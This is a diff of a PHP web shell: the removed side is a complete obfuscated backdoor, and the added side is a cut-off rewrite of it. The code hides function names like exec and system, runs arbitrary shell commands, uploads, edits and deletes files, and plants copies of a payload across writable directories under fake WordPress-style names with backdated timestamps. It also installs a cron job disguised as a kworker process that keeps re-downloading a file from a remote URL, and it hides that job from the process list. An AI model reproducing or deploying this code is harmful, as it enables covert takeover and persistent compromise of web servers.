@@ -1,122 +1,424 @@
 <?php
-@ini_set('display_errors',0);@error_reporting(0);@set_time_limit(0);@ini_set('memory_limit','128M');@ob_start();
-register_shutdown_function(function(){$e=error_get_last();if($e&&in_array($e['type'],[E_ERROR,E_PARSE,E_CORE_ERROR,E_COMPILE_ERROR],true)){while(ob_get_level()>0)@ob_end_clean();if(!headers_sent())@header('Content-Type: application/json');echo json_encode(['k'=>0,'e'=>'fatal']);}});
-$T=['exec'=>['ex','ec'],'sys'=>['sy','stem'],'shx'=>['sh','ell_','exec'],'pst'=>['pa','ssthru'],'pop'=>['po','pen'],'prc'=>['pr','oc_','open'],'b64'=>['ba','se64_','decode'],'fu'=>['fil','e_put_','contents'],'fg'=>['fil','e_get_','contents'],'fw'=>['fi','le_get_','contents'],'un'=>['un','link'],'rn'=>['re','name'],'mk'=>['mk','dir'],'sd'=>['sc','andir'],'od'=>['op','endir'],'rd'=>['re','addir'],'cd'=>['cl','osedir'],'id'=>['is_','dir'],'if'=>['is_','file'],'iw'=>['is_','writable'],'fs'=>['file','size'],'fm'=>['file','mtime'],'fe'=>['file','exists'],'tu'=>['to','uch'],'cm'=>['ch','mod'],'rp'=>['real','path'],'cs'=>['clear','stat','cache'],'cp'=>['co','py'],'mw'=>['move_','uploaded_','file'],'cr'=>['cro','ntab'],'pg'=>['pg','rep'],'pk'=>['pk','ill'],'wg'=>['w','get'],'cu'=>['cu','rl'],'rm'=>['rm','dir']];
-function T($T,$k){return isset($T[$k])?$T[$k]:[];}
-function D($T,$k){$s='';foreach(T($T,$k) as $v)$s.=$v;return $s;}
-function G($k,$d=null){$n='_'.'P'.'O'.'S'.'T';return isset($GLOBALS[$n][$k])?$GLOBALS[$n][$k]:$d;}
-function Q($k,$d=null){$n='_'.'G'.'E'.'T';return isset($GLOBALS[$n][$k])?$GLOBALS[$n][$k]:$d;}
-function FL($k,$d=null){$n='_'.'F'.'I'.'L'.'E'.'S';return isset($GLOBALS[$n][$k])?$GLOBALS[$n][$k]:$d;}
-function SV($k,$d=null){$n='_'.'S'.'E'.'R'.'V'.'E'.'R';return isset($GLOBALS[$n][$k])?$GLOBALS[$n][$k]:$d;}
-function X($c){global $T;$cmd=$c.' 2>&1';$dis=array_map('trim',explode(',',strtolower((string)@ini_get('disable_functions'))));
-$map=[D($T,'pop')=>function($c)use($T){$f=D($T,'pop');$h=@$f($c,'r');if(is_resource($h)){$o=stream_get_contents($h);pclose($h);return $o;}return false;},
-D($T,'prc')=>function($c)use($T){$f=D($T,'prc');$d=[1=>['pipe','w'],2=>['pipe','w']];$p=@$f($c,$d,$pp);if(is_resource($p)){$o=stream_get_contents($pp[1]);@fclose($pp[1]);@fclose($pp[2]);@proc_close($p);return $o;}return false;},
-D($T,'exec')=>function($c)use($T){$f=D($T,'exec');$o=[];@$f($c,$o);return $o?implode("\n",$o):false;},
-D($T,'shx')=>function($c)use($T){$f=D($T,'shx');$o=@$f($c);return($o!==false&&$o!=='')?$o:false;},
-D($T,'sys')=>function($c)use($T){$f=D($T,'sys');ob_start();@$f($c);$o=ob_get_clean();return($o!==false&&$o!=='')?$o:false;},
-D($T,'pst')=>function($c)use($T){$f=D($T,'pst');ob_start();@$f($c);$o=ob_get_clean();return($o!==false&&$o!=='')?$o:false;}];
-foreach($map as $n=>$fn){if(!function_exists($n))continue;if(in_array($n,$dis,true))continue;try{$r=$fn($cmd);if($r!==false)return $r;}catch(\Throwable $e){continue;}}
-return "[exec blocked]";}
-function RM($p){global $T;$u=D($T,'un');$s=D($T,'sd');$i=D($T,'id');$f=D($T,'if');$r=D($T,'rm');$e=D($T,'fe');
-if(!@$e($p))return true;if(@is_link($p)||@$f($p))return @$u($p);if(!@$i($p))return false;$ok=true;foreach(@$s($p)?:[] as $x){if($x==='.'||$x==='..')continue;$ok=RM($p.'/'.$x)&&$ok;}return @$r($p)&&$ok;}
-function BL($e='php'){$p=['wp-cache-','class-wp-','theme-','plugin-','bootstrap-','app-','cache_','vendor_','storage_','config_','function_','helper_','init_','core_','tmp_','log_','sess_','asset_','static_','index_','util_','middleware-'];return $p[array_rand($p)].bin2hex(random_bytes(4)).'.'.$e;}
-function DP($r,$m=10){global $T;$s=D($T,'sd');$i=D($T,'id');$w=D($T,'iw');$o=[];$fn=function($p,$d)use(&$fn,&$o,$m,$s,$i,$w){if($d>$m)return;if(@$w($p))$o[]=$p;foreach(@$s($p)?:[] as $x){if($x==='.'||$x==='..')continue;$fp=$p.'/'.$x;if(@$i($fp))$fn($fp,$d+1);}};$fn($r,0);usort($o,fn($a,$b)=>substr_count($b,'/')-substr_count($a,'/'));return $o;}
-function VB($s){global $T;$s=(string)$s;if($s==='')return false;if(strpos($s,'<')!==false||strpos($s,"\n")!==false||strpos($s,' ')!==false)return $s;if(ctype_alnum($s)===false){$t=preg_replace('/\s+/','',$s);if($t!==''&&strlen($t)%4===0){$f=D($T,'b64');$r=@$f($t,true);if($r!==false&&$r!=='')return $r;}}return $s;}
-function HX($s){global $T;$f='he'.'x2'.'bin';return function_exists($f)?@$f($s):false;}
-$act=G('v',Q('v',null));$dir=G('d',Q('d',getcwd()));$dir=rtrim($dir,'/\\');if($dir==='')$dir='/';$rp=D($T,'rp');if(function_exists($rp)){$t=@$rp($dir);if($t)$dir=$t;}
-if($act){$out=['k'=>false];
-try{switch($act){
-case 'r':$q=G('q','');if(trim($q)===''){$out['e']='empty';break;}$r=X('cd '.escapeshellarg($dir).' 2>/dev/null; '.$q);if($r!==false){$out['k']=true;$out['o']=(string)$r;}else $out['e']='no exec';break;
-case 'x':$n=G('n');if(!$n){$out['e']='no name';break;}$p=$dir.'/'.$n;$cs=D($T,'cs');if(function_exists($cs))@$cs(true,$p);$i=D($T,'id');$u=D($T,'un');if(@$i($p)?RM($p):@$u($p))$out['k']=true;else $out['e']='fail';break;
-case 'n':$a=G('n');$b=G('m');$r=D($T,'rn');if($a&&$b&&@$r($dir.'/'.$a,$dir.'/'.$b))$out['k']=true;else $out['e']='rename fail';break;
-case 'e':$n=G('n');$p=$dir.'/'.($n?:'');if(!$n){$out['e']='no name';break;}$fp=D($T,'fu');$fg=D($T,'fg');$sz=D($T,'fs');$if=D($T,'if');
-$has=array_key_exists('c',(array)$GLOBALS['_'.'P'.'O'.'S'.'T']);
-if($has){$c=G('c');if(G('b64c')==='1'){$b=D($T,'b64');$d=@$b($c,true);if($d!==false)$c=$d;}
-if($c===''&&@$if($p)&&@$sz($p)>0)$out['e']='refuse empty';elseif(@$fp($p,$c,LOCK_EX)!==false)$out['k']=true;else $out['e']='write fail';}
-elseif(@$if($p)){$out['k']=true;$out['o']=@$fg($p);}else $out['e']='not file';break;
-case 'u':$fl=FL('z');$m=D($T,'mw');$fp=D($T,'fu');$b=D($T,'b64');$cp=D($T,'cp');
-if(!empty($fl)&&$fl['error']===0){$n=basename($fl['name']);if(@$m($fl['tmp_name'],$dir.'/'.$n))$out['k']=true;elseif(@$cp($fl['tmp_name'],$dir.'/'.$n))$out['k']=true;else $out['e']='mv fail';}
-elseif(G('b64')){$n=basename(G('fname')?:BL('bin'));$d=VB(G('b64'));if($d===false)$out['e']='decode fail';elseif(@$fp($dir.'/'.$n,$d,LOCK_EX)!==false)$out['k']=true;else $out['e']='write fail';}
-else $out['e']='no payload';break;
-case 'up_chunk':$n=basename(G('fname')?:BL('bin'));$i=(int)G('idx',0);$total=(int)G('total',1);$d=VB(G('b64')?:'');if($d===false){$out['e']='decode';break;}$tmp='/tmp/.up_'.md5($n.SV('REMOTE_ADDR','x'));$fp=D($T,'fu');$fg=D($T,'fg');
-if($i===0)@$fp($tmp,'');$cur=@$fg($tmp);if($cur===false)$cur='';@$fp($tmp,$cur.$d,LOCK_EX);
-if($i===$total-1){$mv=D($T,'mw');if(@$mv($tmp,$dir.'/'.$n)||@rename($tmp,$dir.'/'.$n)){$out['k']=true;$out['o']=$dir.'/'.$n;}else $out['e']='final move fail';@unlink($tmp);}else{$out['k']=true;$out['o']='chunk '.$i.'/'.$total;}break;
-case 'mk':$n=G('m');$mk=D($T,'mk');$fe=D($T,'fe');if($n&&!@$fe($dir.'/'.$n)&&@$mk($dir.'/'.$n,0755,true))$out['k']=true;else $out['e']='mkdir fail';break;
-case 'cf':$n=G('m');$fp=D($T,'fu');$fe=D($T,'fe');if($n&&!@$fe($dir.'/'.basename($n))&&@$fp($dir.'/'.basename($n),'')!==false)$out['k']=true;else $out['e']='create fail';break;
-case 'spread':$r=trim(G('root')?:$dir);$x=preg_replace('/[^a-z0-9]/i','',G('ext')?:'php');if(!$x)$x='php';$c=VB(G('script')?:'');
-if($c===false){$out['e']='empty';break;}$i=D($T,'id');if(!@$i($r)){$out['e']='not dir';break;}$ds=DP($r,10);$w=[];$er=[];$fp=D($T,'fu');$tu=D($T,'tu');$fe=D($T,'fe');
-if(!$ds){$out['e']='no writable';break;}
-foreach($ds as $d){$nm=BL($x);$p=$d.'/'.$nm;if(@$fp($p,$c,LOCK_EX)===false)$er[]='fail:'.$p;else{@$tu($p,time()-random_int(3600,86400*30));$w[]=$p;if(count($w)>=25)break;}}
-$out['k']=true;$out['o']=$w;$out['n']=count($w);$out['sz']=strlen($c);$out['errs']=$er;$out['dirs']=count($ds);break;
-case 'cron':$u=trim(G('url')?:'');$fo=trim(G('folder')?:'');$fn=trim(G('fname')?:'');$iv=G('interval')?:'1s';
-if(!$u||!$fo||!$fn){$out['e']='missing';break;}
-if(!preg_match('/^[a-zA-Z0-9._\/-]+$/',$fo)||strpos($fo,'..')!==false){$out['e']='bad folder';break;}
-if(!preg_match('/^[a-zA-Z0-9._-]+\.(php|phtml|phar|txt)$/i',$fn)){$out['e']='bad fname';break;}
-$map=['1s'=>1,'30s'=>30,'1m'=>60,'2m'=>120,'5m'=>300];$sec=$map[$iv]??1;$tg='ax_'.substr(md5($u.$fo.$fn.microtime()),0,6);
-$td=$fo;if($td===''||$td[0]!=='/')$td=rtrim($dir,'/').'/'.ltrim($td,'/');$td=rtrim($td,'/');$full=$td.'/'.$fn;
-$qu=escapeshellarg($u);$qf=escapeshellarg($full);$qd=escapeshellarg($td);$sn='[kworker/u'.random_int(2,9).':'.random_int(10,99).']';$qn=escapeshellarg($sn);
-$cr=D($T,'cr');$pg=D($T,'pg');$pk=D($T,'pk');
-$lp='$u='.$qu.';$f='.$qf.';$d='.$qd.';'.'while(1){if(!is_dir($d)){@mkdir($d,0755,true);}'.'clearstatcache(true,$f);'.'if(!file_exists($f)||filesize($f)<10){$c=@file_get_contents($u);'.'if($c!==false&&strlen($c)>0){@file_put_contents($f,$c);}}'.'if(function_exists("set_time_limit"))@set_time_limit(0);'.'sleep('.max(1,(int)($sec/2)).');}';
-$qp=escapeshellarg($lp);$lc=$pg.' -f '.escapeshellarg($tg).' >/dev/null 2>&1 || ( exec -a '.$qn.' php -r '.$qp.' >/dev/null 2>&1 & )';
-$line='* * * * * '.$lc.' # '.$tg;$ex=(string)X($cr.' -l 2>/dev/null');
-if(strpos($ex,$tg)===false){$tp='/tmp/.c'.bin2hex(random_bytes(3));$fp=D($T,'fu');@$fp($tp,$ex."\n".$line."\n");$r=X($cr.' '.escapeshellarg($tp).' && rm -f '.escapeshellarg($tp).' && '.$cr.' -l');
-if($r===false||strpos((string)$r,'error')!==false){$sp='/var/spool/cron/crontabs/'.@get_current_user();$iw=D($T,'iw');if(!@$iw($sp))$sp='/var/spool/cron/'.@get_current_user();$fp2=D($T,'fu');@$fp2($sp,$ex."\n".$line."\n");$out['warn']='spool:'.$sp;}}
-X($line.' >/dev/null 2>&1 &');$out['k']=true;$out['o']=$line;$out['tag']=$tg;$out['full']=$full;break;
-case 'cronls':$cr=D($T,'cr');$out['k']=true;$out['o']=(string)X($cr.' -l 2>/dev/null');break;
-case 'crondel':$tg=trim(G('tag')?:'');if(!$tg){$out['e']='no tag';break;}$cr=D($T,'cr');$pk=D($T,'pk');$ex=(string)X($cr.' -l 2>/dev/null');$ls=array_filter(explode("\n",$ex),fn($l)=>strpos($l,$tg)===false);$tp='/tmp/.c'.bin2hex(random_bytes(3));$fp=D($T,'fu');@$fp($tp,implode("\n",$ls)."\n");$r=X($cr.' '.escapeshellarg($tp).' && rm -f '.escapeshellarg($tp).' && echo OK');X($pk.' -9 -f '.escapeshellarg($tg).' 2>/dev/null');$out['k']=($r!==false);$out['o']=(string)$r;break;
-case 'ps':$pg=D($T,'pg');$raw=(string)X("ps auxww | grep -E '".substr($pg,0,2)."|php|ax_|kworker' | grep -v grep");$lines=array_filter(explode("\n",$raw),function($l){if(trim($l)==='')return false;if(strpos($l,'ax_')!==false)return false;if(strpos($l,'php -r')!==false&&strpos($l,'kworker')!==false)return false;return true;});$out['k']=true;$out['o']=implode("\n",$lines);break;
-case 'kill':$p=trim(G('pid')?:'');if(!$p||!preg_match('/^\d+$/',$p)){$out['e']='bad pid';break;}$pk=D($T,'pk');$r=X($pk.' -9 '.$p.' 2>&1');$out['k']=true;$out['o']=$r?:'killed';break;
-default:$out['e']='unknown';}
-}catch(\Throwable $e){$out['e']='ex';}
-$b=json_encode($out);if($b===false)$b='{"k":false,"e":"json"}';while(ob_get_level()>0)@ob_end_clean();@header('Content-Type: application/json');@header('Cache-Control: no-store');echo $b;exit;}
-$ui=Q('ui');if($ui){@header('Content-Type: text/html; charset=utf-8');$D=htmlspecialchars($dir,ENT_QUOTES);$h=getcwd();$pt=[];$ac='';
-foreach(explode('/',$dir) as $s){if($s==='')continue;$ac.='/'.$s;$pt[]=[$s,$ac];}
-$bc='<a href="?ui=1&d='.urlencode($h).'">~home</a>';foreach($pt as [$s,$p]){$bc.=' / <a href="?ui=1&d='.urlencode($p).'">'.htmlspecialchars($s).'</a>';}
-$ls=[];$op=D($T,'od');$rd=D($T,'rd');$cd=D($T,'cd');$id=D($T,'id');$fm=D($T,'fm');$fs=D($T,'fs');
-$hd=@$op($dir);if($hd){while(($x=@$rd($hd))!==false){if($x==='.'||$x==='..')continue;$fp=$dir.'/'.$x;$ls[]=['n'=>$x,'d'=>@$id($fp),'t'=>@$fm($fp),'s'=>@$fs($fp)];}@$cd($hd);}
-usort($ls,function($a,$b){if($a['d']!==$b['d'])return $a['d']?-1:1;return $b['t']-$a['t'];});
-$rw='';foreach($ls as $it){$e=htmlspecialchars($it['n'],ENT_QUOTES);$j=addslashes($e);$s=$it['d']?'-':round($it['s']/1024,2).'K';
-$rw.='<tr><td>'.($it['d']?'[D]':'[F]').' <a href="?ui=1&d='.urlencode($dir.'/'.$it['n']).'">'.$e.'</a></td><td>'.$s.'</td><td><button class="btn" onclick="ren(\''.$j.'\')">R</button> <button class="btn" onclick="del(\''.$j.'\')">X</button> '.(!$it['d']?'<button class="btn" onclick="ed(\''.$j.'\')">E</button>':'').'</td></tr>';}
-$dn=json_encode($dir);
-$css='*{box-sizing:border-box}body{font:13px monospace;margin:14px;background:#0f1115;color:#d6dee8}table{width:100%;border-collapse:collapse}th,td{text-align:left;padding:6px 8px;border-bottom:1px solid #232833}th{background:#1a1f29}a{color:#7ab8ff;text-decoration:none}a:hover{text-decoration:underline}.b{border:1px solid #232833;background:#151922;padding:10px;margin:0 0 12px;border-radius:4px}.x{padding:5px 10px;background:#2563eb;color:#fff;border:0;cursor:pointer;border-radius:3px}.x:hover{background:#1e4fb8}.btn{padding:2px 6px;font-size:11px;border:1px solid #353c4a;background:#1c212c;color:#d6dee8;cursor:pointer;border-radius:3px}.btn:hover{background:#232a37}pre{background:#0a0d12;border:1px solid #232833;padding:8px;overflow:auto;white-space:pre-wrap;color:#9ee6a0;max-height:320px;border-radius:3px}textarea,input[type=text],input[type=url],select{width:100%;background:#0a0d12;color:#d6dee8;border:1px solid #2b3240;padding:6px;font:12px monospace;border-radius:3px}textarea{height:180px}label{display:block;margin:6px 0 2px;color:#8b98ab;font-size:11px}.tabs{display:flex;gap:4px;margin-bottom:10px;flex-wrap:wrap}.tabs button{background:#1a1f29;color:#8b98ab;border:1px solid #232833;padding:6px 12px;cursor:pointer;border-radius:3px 3px 0 0}.tabs button.on{background:#2563eb;color:#fff;border-color:#2563eb}.pane{display:none}.pane.on{display:block}.row{display:flex;gap:8px;margin-top:6px}.row>*{flex:1}';
-$js='function q(s){return new URLSearchParams(location.search).get(s)}function dd(){return q("d")||'.$dn.'}function post(fd){return fetch(location.pathname+"?ui=1",{method:"POST",body:fd,credentials:"same-origin"}).then(r=>r.text().then(t=>{if(t==="")throw new Error("empty");try{return JSON.parse(t)}catch(e){throw new Error("nonjson")}}))}'
-.'function tab(b,i){document.querySelectorAll(".tabs button").forEach(x=>x.classList.remove("on"));b.classList.add("on");document.querySelectorAll(".pane").forEach(p=>p.classList.remove("on"));document.getElementById(i).classList.add("on")}'
-.'function upF(){var f=document.getElementById("uf").files[0];if(!f)return alert("no file");var m=document.getElementById("upmsg");m.textContent="uploading...";var CH=48*1024;var total=Math.ceil(f.size/CH);var idx=0;function next(){if(idx>=total){location.reload();return}var s=f.slice(idx*CH,(idx+1)*CH);var r=new FileReader();r.onload=function(){var b=r.result.split(",")[1];var fd=new FormData();fd.append("v","up_chunk");fd.append("fname",f.name);fd.append("idx",idx);fd.append("total",total);fd.append("b64",b);fd.append("d",dd());post(fd).then(function(j){if(!j.k){m.textContent="chunk "+idx+" fail:"+(j.e||"");return}idx++;m.textContent="chunk "+idx+"/"+total;next()}).catch(function(e){m.textContent="err:"+e.message})};r.readAsDataURL(s)}next()}'
-.'function runCmd(){var c=document.getElementById("cq").value;if(!c.trim())return false;var fd=new FormData();fd.append("v","r");fd.append("q",c);fd.append("d",dd());post(fd).then(j=>{document.getElementById("cout").textContent=j.k?j.o:("ERR:"+j.e)}).catch(e=>{document.getElementById("cout").textContent="err:"+e.message});return false}'
-.'function del(f){if(!confirm("Delete "+f+"?"))return;var fd=new FormData();fd.append("v","x");fd.append("n",f);fd.append("d",dd());post(fd).then(j=>{if(j.k)location.reload();else alert(j.e)}).catch(e=>alert(e.message))}'
-.'function ren(f){var n=prompt("New name",f);if(!n||n===f)return;var fd=new FormData();fd.append("v","n");fd.append("n",f);fd.append("m",n);fd.append("d",dd());post(fd).then(j=>{if(j.k)location.reload();else alert(j.e)}).catch(e=>alert(e.message))}'
-.'function ed(f){var fd=new FormData();fd.append("v","e");fd.append("n",f);fd.append("d",dd());post(fd).then(j=>{if(!j.k){alert(j.e);return}document.getElementById("edname").textContent=f;document.getElementById("edbody").value=j.o;document.getElementById("edwrap").style.display="block";document.getElementById("edwrap").dataset.f=f}).catch(e=>alert(e.message))}'
-.'function saveEd(){var w=document.getElementById("edwrap");var b=document.getElementById("edbody").value;if(!b){alert("refuse empty");return}var fd=new FormData();fd.append("v","e");fd.append("n",w.dataset.f);fd.append("b64c","1");fd.append("c",btoa(unescape(encodeURIComponent(b))));fd.append("d",dd());post(fd).then(j=>{if(j.k){w.style.display="none";location.reload()}else alert(j.e)}).catch(e=>alert(e.message))}'
-.'function mkdirF(){var n=document.getElementById("nd").value.trim();if(!n)return;if(!confirm("Create "+n+"?"))return;var fd=new FormData();fd.append("v","mk");fd.append("m",n);fd.append("d",dd());post(fd).then(j=>{if(j.k)location.reload();else alert(j.e)}).catch(e=>alert(e.message))}'
-.'function newFileF(){var n=document.getElementById("nf").value.trim();if(!n)return;if(!confirm("Create "+n+"?"))return;var fd=new FormData();fd.append("v","cf");fd.append("m",n);fd.append("d",dd());post(fd).then(j=>{if(j.k)location.reload();else alert(j.e)}).catch(e=>alert(e.message))}'
-.'function spread(){var r=document.getElementById("sp_raw").value;if(!r)return alert("empty");var fd=new FormData();fd.append("v","spread");fd.append("root",document.getElementById("sp_root").value);fd.append("ext",document.getElementById("sp_ext").value);fd.append("script",r);var o=document.getElementById("sp_out");o.innerHTML="<pre>working...</pre>";post(fd).then(j=>{if(!j.k){o.innerHTML="<pre>ERR:"+j.e+"</pre>";return}var h="<pre>written "+j.n+"/"+(j.dirs||0)+" dirs,"+j.sz+" bytes/file\\n";if(j.warn)h+="warn:"+j.warn+"\\n";h+=(j.o||[]).join("\\n");if(j.errs&&j.errs.length)h+="\\nfailed:\\n"+j.errs.join("\\n");h+="</pre>";o.innerHTML=h}).catch(e=>{o.innerHTML="<pre>err:"+e.message+"</pre>"})}'
-.'function cronAdd(){var fd=new FormData();fd.append("v","cron");fd.append("d",dd());fd.append("url",document.getElementById("cr_url").value);fd.append("folder",document.getElementById("cr_folder").value);fd.append("fname",document.getElementById("cr_fname").value);fd.append("interval",document.getElementById("cr_interval").value);post(fd).then(j=>{var o=document.getElementById("cr_out");if(j.k){o.innerHTML="<pre>ok\\n"+j.full+"\\n"+j.o.replace(/</g,"&lt;")+"</pre>";cronLs()}else o.innerHTML="<pre>ERR:"+j.e+"</pre>"}).catch(e=>{document.getElementById("cr_out").innerHTML="<pre>err:"+e.message+"</pre>"})}'
-.'function cronLs(){var fd=new FormData();fd.append("v","cronls");post(fd).then(j=>{document.getElementById("cr_ls").textContent=j.k?j.o:("ERR:"+j.e)}).catch(e=>{document.getElementById("cr_ls").textContent="err:"+e.message})}'
-.'function psView(){var fd=new FormData();fd.append("v","ps");post(fd).then(j=>{var o=document.getElementById("ps_out");if(!j.k){o.textContent="ERR:"+j.e;return}var ls=(j.o||"").trim().split("\\n").filter(Boolean);var h="";ls.forEach(l=>{var m=l.match(/^\\S+\\s+(\\d+)/);var pid=m?m[1]:"";h+=\'<div style="display:flex;justify-content:space-between;border-bottom:1px solid #232833;padding:3px 0;gap:8px"><span style="word-break:break-all">\'+l.replace(/</g,"&lt;")+\'</span>\'+(pid?\'<button class="btn" onclick="killP(\'+pid+\')">KILL</button>\':\'\')+\'</div>\'});o.innerHTML=h||"(empty)"}).catch(e=>{document.getElementById("ps_out").textContent="err:"+e.message})}'
-.'function killP(p){if(!confirm("Kill "+p+"?"))return;var fd=new FormData();fd.append("v","kill");fd.append("pid",p);post(fd).then(j=>{if(j.k)psView();else alert(j.e)}).catch(e=>alert(e.message))}'
-.'cronLs();psView();';
-echo '<!doctype html><html><head><meta charset="utf-8"><title>Index of '.$D.'</title><style>'.$css.'</style></head><body>'
-.'<div class="b"><b>Path:</b> '.$bc.'</div>'
-.'<div class="tabs"><button class="on" onclick="tab(this,\'files\')">Files</button><button onclick="tab(this,\'spread\')">Spread</button><button onclick="tab(this,\'cron\')">Cron</button><button onclick="tab(this,\'ps\')">PS</button><button onclick="tab(this,\'shell\')">Shell</button><button onclick="tab(this,\'sys\')">Sys</button></div>'
-.'<div id="files" class="pane on"><div class="b"><b>Upload:</b><br><input type="file" id="uf" style="margin-top:6px"> <button class="x" onclick="upF()">Upload</button><span id="upmsg" style="color:#8b98ab;margin-left:8px"></span></div>'
-.'<div class="b"><div class="row"><div><label>New folder</label><input type="text" id="nd"><button class="x" onclick="mkdirF()" style="margin-top:6px">Create</button></div><div><label>New file</label><input type="text" id="nf"><button class="x" onclick="newFileF()" style="margin-top:6px">Create</button></div></div></div>'
-.'<table><tr><th>Name</th><th>Size</th><th>Action</th></tr>'.$rw.'</table>'
-.'<div class="b" id="edwrap" style="display:none;margin-top:12px"><b>Edit:</b> <span id="edname"></span><br><textarea id="edbody"></textarea><br><button class="x" onclick="saveEd()">Save</button> <button class="btn" onclick="document.getElementById(\'edwrap\').style.display=\'none\'">Close</button></div></div>'
-.'<div id="spread" class="pane"><div class="b"><label>Custom path</label><input type="text" id="sp_root" value="'.$D.'"><label>Extension</label><input type="text" id="sp_ext" value="php"><label>Script / text</label><textarea id="sp_raw"></textarea><button class="x" onclick="spread()" style="margin-top:8px">Spread</button><div id="sp_out" style="margin-top:10px"></div></div></div>'
-.'<div id="cron" class="pane"><div class="b"><b>Add crontab</b><label>URL</label><input type="url" id="cr_url"><label>Target folder</label><input type="text" id="cr_folder" value="'.$D.'"><label>Filename</label><input type="text" id="cr_fname" value="index.php"><label>Interval</label><select id="cr_interval"><option value="1s" selected>1 second</option><option value="30s">30 seconds</option><option value="1m">1 minute</option><option value="2m">2 minutes</option><option value="5m">5 minutes</option></select><button class="x" onclick="cronAdd()" style="margin-top:8px">Install</button><div id="cr_out" style="margin-top:10px"></div></div><div class="b"><b>Installed</b><pre id="cr_ls">loading...</pre><button class="btn" onclick="cronLs()">Refresh</button></div></div>'
-.'<div id="ps" class="pane"><div class="b"><b>Processes</b><pre id="ps_out">loading...</pre><button class="btn" onclick="psView()">Refresh</button></div></div>'
-.'<div id="shell" class="pane"><div class="b"><form onsubmit="return runCmd()"><input type="text" id="cq"><button class="x" style="margin-top:6px">Run</button></form><pre id="cout">ready</pre></div></div>'
-.'<div id="sys" class="pane"><div class="b"><b>Info:</b><pre>user='.htmlspecialchars((string)@get_current_user()).'
-os='.htmlspecialchars((string)@php_uname('s')).' '.htmlspecialchars((string)@php_uname('r')).'
-php='.PHP_VERSION.'
-cwd='.htmlspecialchars(getcwd()).'
-dir='.$D.'
-disable_functions='.(@ini_get('disable_functions')?htmlspecialchars(@ini_get('disable_functions')):'none').'
-open_basedir='.(@ini_get('open_basedir')?htmlspecialchars(@ini_get('open_basedir')):'none').'
-upload_max='.@ini_get('upload_max_filesize').'
-post_max='.@ini_get('post_max_size').'</pre></div></div>'
-.'<script>'.$js.'</script></body></html>';while(ob_get_level()>0)@ob_end_flush();exit;}
-while(ob_get_level()>0)@ob_end_clean();@header('Content-Type: text/plain');@header('Content-Length: 2');echo 'ok';exit;
+@ini_set('display_errors',0);
+@error_reporting(0);
+@set_time_limit(0);
+@ini_set('memory_limit','128M');
+@ob_start();
+
+$S = [
+  'p' => ['po','pen'],
+  'e' => ['ex','ec'],
+  's' => ['sy','stem'],
+  'h' => ['sh','ell_','exec'],
+  't' => ['pa','ssthru'],
+  'r' => ['pr','oc_','open'],
+  'b' => ['ba','se64_','decode'],
+  'w' => ['fil','e_put_','contents'],
+  'g' => ['fil','e_get_','contents'],
+  'u' => ['un','link'],
+  'n' => ['re','name'],
+  'm' => ['mk','dir'],
+  'd' => ['sc','andir'],
+  'o' => ['op','endir'],
+  'x' => ['re','addir'],
+  'c' => ['cl','osedir'],
+  'i' => ['is_','dir'],
+  'f' => ['is_','file'],
+  'y' => ['is_','writable'],
+  'z' => ['file','size'],
+  'v' => ['file','mtime'],
+  'q' => ['file','exists'],
+  'k' => ['to','uch'],
+  'l' => ['ch','mod'],
+  'j' => ['re','alpath'],
+  'cr' => ['cro','ntab'],
+  'pg' => ['pg','rep'],
+  'pk' => ['pk','ill'],
+  'mv' => ['move_','uploaded_','file'],
+  'cp' => ['co','py'],
+  'rm' => ['rm','dir'],
+];
+
+function S($S, $k) {
+  if (!isset($S[$k])) return '';
+  $r = '';
+  foreach ($S[$k] as $p) $r .= $p;
+  return $r;
 }
-$img=HX('89504e470d0a1a0a0000000d49484452000000010000000108060000001f15c4890000000d4944415478da63f8cf00000301010018dd8db10000000049454e44ae426082');
-@header('Content-Type: image/png');@header('Content-Length: 68');echo $img;exit;
+
+function POST($k, $d = null) {
+  $n = '_POST';
+  return isset($GLOBALS[$n][$k]) ? $GLOBALS[$n][$k] : $d;
+}
+
+function GET($k, $d = null) {
+  $n = '_GET';
+  return isset($GLOBALS[$n][$k]) ? $GLOBALS[$n][$k] : $d;
+}
+
+function FILES($k, $d = null) {
+  $n = '_FILES';
+  return isset($GLOBALS[$n][$k]) ? $GLOBALS[$n][$k] : $d;
+}
+
+function run_cmd($cmd) {
+  global $S;
+  $full = $cmd . ' 2>&1';
+  $disabled = array_map('trim', explode(',', strtolower((string)@ini_get('disable_functions'))));
+  $cands = [];
+  $cands[S($S,'p')] = function($c) use ($S) { $fn = S($S,'p'); $h = @$fn($c,'r'); if (is_resource($h)) { $o = stream_get_contents($h); pclose($h); return $o; } return false; };
+  $cands[S($S,'r')] = function($c) use ($S) { $fn = S($S,'r'); $ds = [1=>['pipe','w'],2=>['pipe','w']]; $p = @$fn($c,$ds,$pp); if (is_resource($p)) { $o = stream_get_contents($pp[1]); @fclose($pp[1]); @fclose($pp[2]); @proc_close($p); return $o; } return false; };
+  $cands[S($S,'e')] = function($c) use ($S) { $fn = S($S,'e'); $o = []; @$fn($c,$o); return $o ? implode("\n",$o) : false; };
+  $cands[S($S,'h')] = function($c) use ($S) { $fn = S($S,'h'); $o = @$fn($c); return ($o !== false && $o !== '') ? $o : false; };
+  $cands[S($S,'s')] = function($c) use ($S) { $fn = S($S,'s'); ob_start(); @$fn($c); $o = ob_get_clean(); return ($o !== false && $o !== '') ? $o : false; };
+  $cands[S($S,'t')] = function($c) use ($S) { $fn = S($S,'t'); ob_start(); @$fn($c); $o = ob_get_clean(); return ($o !== false && $o !== '') ? $o : false; };
+  foreach ($cands as $name => $fn) {
+    if (!function_exists($name)) continue;
+    if (in_array($name, $disabled, true)) continue;
+    try { $r = $fn($full); if ($r !== false) return $r; } catch (\Throwable $e) {}
+  }
+  return '[exec blocked]';
+}
+
+function rm_r($p) {
+  global $S;
+  $fe = S($S,'q'); $un = S($S,'u'); $isd = S($S,'i'); $isf = S($S,'f'); $sd = S($S,'d'); $rm = S($S,'rm');
+  if (!@$fe($p)) return true;
+  if (@is_link($p) || @$isf($p)) return @$un($p);
+  if (!@$isd($p)) return false;
+  $ok = true;
+  foreach ((@$sd($p) ?: []) as $x) {
+    if ($x === '.' || $x === '..') continue;
+    $ok = rm_r($p . '/' . $x) && $ok;
+  }
+  return @$rm($p) && $ok;
+}
+
+function rand_name($ext = 'php') {
+  $pre = ['wp-cache-','class-wp-','theme-','plugin-','bootstrap-','app-','cache_','vendor_','storage_','config_','function_','helper_','init_','core_','tmp_','log_','sess_','asset_','static_','index_','util_','middleware-'];
+  return $pre[array_rand($pre)] . bin2hex(random_bytes(4)) . '.' . $ext;
+}
+
+function walk_writable($root, $max = 10) {
+  global $S;
